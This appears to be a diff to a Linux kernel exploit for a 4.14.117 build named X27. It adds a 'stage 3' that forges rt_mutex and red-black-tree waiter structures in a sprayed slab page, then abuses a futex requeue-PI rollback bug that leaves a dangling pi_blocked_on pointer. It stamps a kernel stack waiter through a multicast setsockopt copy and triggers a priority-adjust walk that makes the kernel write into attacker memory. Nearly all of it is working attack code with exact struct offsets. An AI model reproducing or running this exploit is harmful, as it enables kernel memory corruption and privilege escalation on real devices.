@@ -29,7 +29,7 @@
  *                    [--threads N] [--scan N] [--repeats N]
  *                    [--leak-cpu N] [--parent-cpu N] [--brute-threads N]
  *                    [--sweep ...] [--batch N --batch-step N --batch-spread]
- *                    [--peek] [--drain-recheck]
+ *                    [--peek] [--drain-recheck] [--marker] [--hold]
  */
 #include "x27_ks.h"
 
@@ -58,6 +58,8 @@ static int g_max_dgrams = 1536;
 static int g_probe_warm = 0;
 static int g_do_peek = 0;
 static int g_drain_recheck = 0;
+static int g_marker = 0;
+static int g_hold = 0;
 static uint64_t g_t0;
 
 /* ---- cheap mm-page oracle (helper process) ----------------------------
@@ -415,7 +417,269 @@ static void kill_reap_all(pid_t *ps, int n) {
         if (ps[i] > 0) { waitpid(ps[i], NULL, 0); ps[i] = -1; }
 }
 
+/* ===================== stage 3: page-S fake object + stamp/trigger =====================
+ * X27 (4.14.117, no DEBUG_RT_MUTEXES / DEBUG_SPINLOCK):
+ *   struct rt_mutex @ L:  +0x00 wait_lock (qspinlock, 0=unlocked)
+ *                         +0x08 waiters.rb_root.rb_node
+ *                         +0x10 waiters.rb_leftmost
+ *                         +0x18 owner
+ *   struct rt_mutex_waiter @ P (placeholder, also an rb_node):
+ *     +0x00 tree.__rb_parent_color (P|1 black)  +0x08 rb_right  +0x10 rb_left
+ *     +0x30 task  +0x38 lock (=L)  +0x40 prio (=0)  +0x48 deadline
+ *   Kernel stack waiter W (MCAST copy W=E-0x210, waiter=E-0x190 -> offset 0x80):
+ *     stamped pc/right/left/task/lock/prio(139).
+ * Trigger: T (waiter thread) is PI-boosted to 120 by F blocked on chain; W->prio=139
+ * != T->prio=120 -> rt_mutex_adjust_pi -> chain -> trylock(fake lock) -> requeue path
+ * (w28=1) -> rb_erase_cached(W, L+8) with stamped pc/right/left, then re-insert W
+ * under ph: ph->rb_right = W (visible in page S via MSG_PEEK).  L->owner==0 so the
+ * chain then unlocks and returns without touching L->waiters.leftmost.
+ * ------------------------------------------------------------------------------------ */
+#define S3_LOCK0            0x500u
+#define S3_PH_OFF           0x30u
+#define S3_P_OFF            0x200u
+#define S3_WAITER_IN_STAMP  0x80u
+
+struct sched_attr_min {
+    uint32_t size;
+    uint32_t sched_policy;
+    uint64_t sched_flags;
+    int32_t sched_nice;
+    uint32_t sched_priority;
+    uint64_t sched_runtime, sched_deadline, sched_period;
+};
+
+static uint32_t g_s3_wait, g_s3_target, g_s3_chain;
+static volatile int g_s3_t_tid, g_s3_t_ready, g_s3_f_started, g_s3_t_waiting;
+static volatile int g_s3_stamped, g_s3_trig_done, g_s3_trig_ret, g_s3_trig_errno;
+static volatile int g_s3_wait_ret, g_s3_wait_errno;
+static uint64_t g_s3_stamp[0x108 / 8] __attribute__((aligned(16)));
+static uint64_t g_s3_lock_addr, g_s3_pc, g_s3_right, g_s3_left;
+static volatile int g_s3_prio = 139;
+static int g_s3_s0 = -1;
+
+static void s3_put_lock(uint8_t *pg, uint64_t S, uint32_t lo, uint64_t owner, uint32_t phprio) {
+    uint64_t lock = S + lo, ph = lock + S3_PH_OFF;
+    *(uint32_t *)(pg + lo + 0x00) = 0;          /* wait_lock (qspinlock unlocked) */
+    *(uint64_t *)(pg + lo + 0x08) = ph;         /* waiters.rb_root.rb_node */
+    *(uint64_t *)(pg + lo + 0x10) = ph;         /* waiters.rb_leftmost */
+    *(uint64_t *)(pg + lo + 0x18) = owner;      /* rt_mutex owner */
+    *(uint64_t *)(pg + lo + S3_PH_OFF + 0x00) = ph | 1;   /* ph black */
+    *(uint64_t *)(pg + lo + S3_PH_OFF + 0x08) = 0;        /* ph->rb_right */
+    *(uint64_t *)(pg + lo + S3_PH_OFF + 0x10) = 0;        /* ph->rb_left */
+    *(uint64_t *)(pg + lo + S3_PH_OFF + 0x38) = lock;     /* ph->lock */
+    *(uint32_t *)(pg + lo + S3_PH_OFF + 0x40) = phprio;   /* ph->prio */
+}
+
+static void s3_build_payload(uint8_t *pg, uint64_t S) {
+    memset(pg, 0, SPRAY_LEN);
+    *(uint64_t *)(pg + RC_MAGIC_OFF) = RC_MAGIC_VAL;
+    *(uint64_t *)(pg + RC_MAGIC_OFF + 8) = S;
+    *(uint32_t *)(pg + RC_IDX_OFF) = 0xffffffffu;
+    s3_put_lock(pg, S, S3_LOCK0, 0, 0);
+}
+
+static long futex6(uint32_t *uaddr, int op, uint32_t val, void *timeout,
+                   uint32_t *uaddr2, uint32_t val3) {
+    return syscall(__NR_futex, uaddr, op, val, timeout, uaddr2, val3);
+}
+static void s3_touch_fpu(void) {
+    volatile double fp = 1.0;
+    fp = fp * 3.141592653589793 + 0.577215664901532;
+    (void)fp;
+}
+static void s3_block_signals(void) {
+    sigset_t all;
+    sigfillset(&all);
+    pthread_sigmask(SIG_BLOCK, &all, NULL);
+}
+static void s3_build_stamp(uint64_t lock) {
+    memset(g_s3_stamp, 0, sizeof g_s3_stamp);
+    uint64_t *w = (uint64_t *)((char *)g_s3_stamp + S3_WAITER_IN_STAMP);
+    w[0] = g_s3_pc;       /* tree.__rb_parent_color */
+    w[1] = g_s3_right;    /* tree.rb_right */
+    w[2] = g_s3_left;     /* tree.rb_left */
+    w[0x30 / 8] = 0;      /* task */
+    w[0x38 / 8] = lock;   /* lock */
+    *(uint32_t *)((char *)w + 0x40) = (uint32_t)g_s3_prio;
+}
+
+static void *s3_waiter_fn(void *arg) {
+    (void)arg;
+    pin_cpu(2);
+    int tid = (int)syscall(__NR_gettid);
+    g_s3_t_tid = tid;
+    int fd = socket(AF_INET, SOCK_DGRAM, 0);
+    s3_block_signals();
+    if (futex6(&g_s3_chain, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0)) {
+        printf("[s3] waiter LOCK_PI(chain) failed errno=%d\n", errno);
+        return NULL;
+    }
+    __atomic_store_n(&g_s3_t_ready, 1, __ATOMIC_RELEASE);
+    while (!__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE))
+        asm volatile("yield" ::: "memory");
+    struct timespec ts;
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    ts.tv_sec += 2;
+    __atomic_store_n(&g_s3_t_waiting, 1, __ATOMIC_RELEASE);
+    long wr = futex6(&g_s3_wait, 11 /*WAIT_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
+                     0, &ts, &g_s3_target, 0);
+    g_s3_wait_ret = (int)wr;
+    g_s3_wait_errno = errno;
+    /* CMP_REQUEUE_PI rollback left this task's pi_blocked_on pointing at the
+     * stack waiter W.  Stamp W via the IPv4 MCAST copy, then never syscall. */
+    s3_touch_fpu();
+    syscall(__NR_sched_yield);
+    s3_touch_fpu();
+    (void)syscall(__NR_getpid); /* drain pending TIF_NEED_RESCHED before stamping */
+    s3_build_stamp(g_s3_lock_addr);
+    setsockopt(fd, 0 /*IPPROTO_IP*/, 43 /*MCAST_BLOCK_SOURCE*/, g_s3_stamp, 0x108);
+    __atomic_store_n(&g_s3_stamped, 1, __ATOMIC_RELEASE);
+    for (;;) asm volatile("yield" ::: "memory");
+    return NULL;
+}
+
+static void *s3_owner_fn(void *arg) {
+    (void)arg;
+    pin_cpu(3);
+    struct sched_attr_min a;
+    memset(&a, 0, sizeof a);
+    a.size = sizeof a;
+    a.sched_policy = 0; /* SCHED_NORMAL */
+    a.sched_nice = 0;
+    syscall(__NR_sched_setattr, (int)syscall(__NR_gettid), &a, 0);
+    if (futex6(&g_s3_target, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0)) {
+        printf("[s3] owner LOCK_PI(target) failed errno=%d\n", errno);
+        return NULL;
+    }
+    while (!__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE)) usleep(200);
+    __atomic_store_n(&g_s3_f_started, 1, __ATOMIC_RELEASE);
+    futex6(&g_s3_chain, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0); /* blocks */
+    for (;;) sleep(1);
+    return NULL;
+}
+
+static void *s3_trigger_fn(void *arg) {
+    (void)arg;
+    pin_cpu(0);
+    while (!__atomic_load_n(&g_s3_stamped, __ATOMIC_ACQUIRE))
+        asm volatile("yield" ::: "memory");
+    struct sched_attr_min t;
+    memset(&t, 0, sizeof t);
+    t.size = sizeof t;
+    t.sched_policy = 3; /* SCHED_BATCH */
+    t.sched_nice = 19;
+    errno = 0;
+    long r = syscall(__NR_sched_setattr, (int)g_s3_t_tid, &t, 0);
+    g_s3_trig_ret = (int)r;
+    g_s3_trig_errno = errno;
+    __atomic_store_n(&g_s3_trig_done, 1, __ATOMIC_RELEASE);
+    for (;;) pause();
+    return NULL;
+}
+
+static int stage3_marker(uint64_t S) {
+    uint8_t *buf = malloc(SPRAY_LEN);
+    if (!buf) return 1;
+    g_s3_lock_addr = S + S3_LOCK0;
+    g_s3_pc = S + S3_P_OFF;
+    g_s3_right = 0;
+    g_s3_left = 0;
+    g_s3_wait = g_s3_target = g_s3_chain = 0;
+    g_s3_t_ready = g_s3_f_started = g_s3_t_waiting = 0;
+    g_s3_stamped = g_s3_trig_done = 0;
+    g_s3_t_tid = -1;
+    pin_cpu(1);
+    printf("[s3] marker: S=%#llx lock=%#llx ph=%#llx pc=%#llx waiter_stamp_off=%#x\n",
+           (unsigned long long)S, (unsigned long long)(S + S3_LOCK0),
+           (unsigned long long)(S + S3_LOCK0 + S3_PH_OFF),
+           (unsigned long long)(S + S3_P_OFF), S3_WAITER_IN_STAMP);
+    fflush(stdout);
+    pthread_t th_t, th_f, th_g;
+    pthread_create(&th_t, NULL, s3_waiter_fn, NULL);
+    for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE)) {
+        printf("[s3] waiter thread not ready\n");
+        free(buf);
+        return 2;
+    }
+    pthread_create(&th_f, NULL, s3_owner_fn, NULL);
+    for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE)) {
+        printf("[s3] owner thread not started\n");
+        free(buf);
+        return 2;
+    }
+    for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_t_waiting, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    usleep(20000);
+    pthread_create(&th_g, NULL, s3_trigger_fn, NULL);
+    errno = 0;
+    long rr = futex6(&g_s3_wait, 12 /*CMP_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
+                     1, (void *)1, &g_s3_target, 0);
+    int rre = errno;
+    printf("[s3] CMP_REQUEUE_PI ret=%ld errno=%d t=%llums\n", rr, rre,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    /* T's FUTEX_WAIT_REQUEUE_PI returns only when its 2 s timeout expires
+     * (futex_requeue's EDEADLK path clears q.rt_waiter and leaves T asleep;
+     * T->pi_blocked_on stays dangling because remove_waiter() cleared the
+     * requeuer's pi_blocked_on instead).  Allow 8 s. */
+    for (int i = 0; i < 8000 && !__atomic_load_n(&g_s3_stamped, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    int stamped = __atomic_load_n(&g_s3_stamped, __ATOMIC_ACQUIRE);
+    printf("[s3] waiter wait_ret=%d wait_errno=%d stamped=%d t_tid=%d t=%llums\n",
+           g_s3_wait_ret, g_s3_wait_errno, stamped, g_s3_t_tid,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    if (!stamped) {
+        printf("[s3] stamp timeout -> no trigger (safe)\n");
+        fflush(stdout);
+        free(buf);
+        return 4;
+    }
+    for (int i = 0; i < 4000 && !__atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    printf("[s3] trigger done=%d ret=%d errno=%d t=%llums\n",
+           __atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE), g_s3_trig_ret,
+           g_s3_trig_errno, (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    usleep(30000);
+    int found = 0;
+    /* The fake lock sits at S+0x500 = page 0 of the reclaimed order-3 slab;
+     * every page of that slab holds one of our dgrams, so page 0's dgram is
+     * what shows ph->rb_right=W.  Scan burst sockets (1 dgram each) and the
+     * first dgram of each spray socket. */
+    for (int pass = 0; pass < 2; pass++) {
+        int ns = pass ? g_spray_socks : g_burst_socks;
+        for (int i = 0; i < ns; i++) {
+            int fd = pass ? g_sv[i][1] : g_bv[i][1];
+            ssize_t n = recv(fd, buf, SPRAY_LEN, MSG_PEEK | MSG_DONTWAIT);
+            if (n != (ssize_t)SPRAY_LEN) continue;
+            uint64_t ph_r = *(uint64_t *)(buf + S3_LOCK0 + S3_PH_OFF + 8);
+            if (ph_r) {
+                uint32_t idx = *(uint32_t *)(buf + RC_IDX_OFF);
+                uint64_t lroot = *(uint64_t *)(buf + S3_LOCK0 + 0x08);
+                uint64_t llm = *(uint64_t *)(buf + S3_LOCK0 + 0x10);
+                printf("[s3] MARKER %s[%d] idx=%u ph_right=%#llx lock_root=%#llx lock_leftmost=%#llx\n",
+                       pass ? "spray" : "burst", i, idx,
+                       (unsigned long long)ph_r, (unsigned long long)lroot,
+                       (unsigned long long)llm);
+                if (g_s3_s0 < 0) g_s3_s0 = pass ? (10000 + i) : i;
+                found++;
+            }
+        }
+    }
+    printf("[s3] marker scan done found=%d s0=%d t=%llums\n", found, g_s3_s0,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    free(buf);
+    return found ? 0 : 3;
+}
+
 static void build_payload(uint8_t *pg, uint64_t S) {
+    if (g_marker) { s3_build_payload(pg, S); return; }
     memset(pg, 0, SPRAY_LEN);
     *(uint64_t *)(pg + RC_MAGIC_OFF) = RC_MAGIC_VAL;
     *(uint64_t *)(pg + RC_MAGIC_OFF + 8) = S;
@@ -582,6 +846,8 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--batch-spread")) g_batch_spread = 1;
         else if (!strcmp(argv[i], "--peek")) g_do_peek = 1;
         else if (!strcmp(argv[i], "--drain-recheck")) g_drain_recheck = 1;
+        else if (!strcmp(argv[i], "--marker")) g_marker = 1;
+        else if (!strcmp(argv[i], "--hold")) g_hold = 1;
         else {
             printf("usage: %s [--pre-slabs N] [--post-slabs N] [--burst-socks N]"
                    " [--spray-socks N] [--probe] [--no-spray] [--threads N]"
@@ -788,6 +1054,20 @@ int main(int argc, char **argv) {
                (unsigned long long)(now_ms() - t0));
         fflush(stdout);
         if (g_do_peek) peek_scan(S);
+    }
+
+    /* ---- 7a2. stage 3 marker: stamp/trigger walk -> kernel write into S --- */
+    if (g_marker) {
+        int rc = stage3_marker(S);
+        printf("[s3] marker rc=%d t=%llums\n", rc,
+               (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+        if (g_hold) {
+            printf("[s3] holding (pause); reboot to recover\n");
+            fflush(stdout);
+            for (;;) pause();
+        }
+        return rc;
     }
 
     /* ---- 7b. cheap-oracle sweep: where does S sit in the mm cache? ---- */
